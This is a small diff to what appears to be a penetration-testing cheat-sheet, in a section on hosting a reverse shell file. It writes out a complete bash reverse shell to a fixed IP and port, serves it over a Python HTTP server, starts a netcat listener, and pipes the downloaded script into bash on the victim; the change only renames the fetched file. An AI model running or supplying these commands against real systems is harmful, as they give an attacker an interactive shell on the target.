@@ -370,7 +370,7 @@ Host a file reverse shell file shell.sh:
 $ echo "/bin/bash -c 'exec bash -i >& /dev/tcp/10.10.16.27/4444 0>&1'" > shell.sh
 $ python -m http.server 8000
 $ nc -nlvp 4444
-$ curl {ip_address}/script.sh | bash # On victim
+$ curl {ip_address}/shell.sh | bash # On victim
 
 -
 
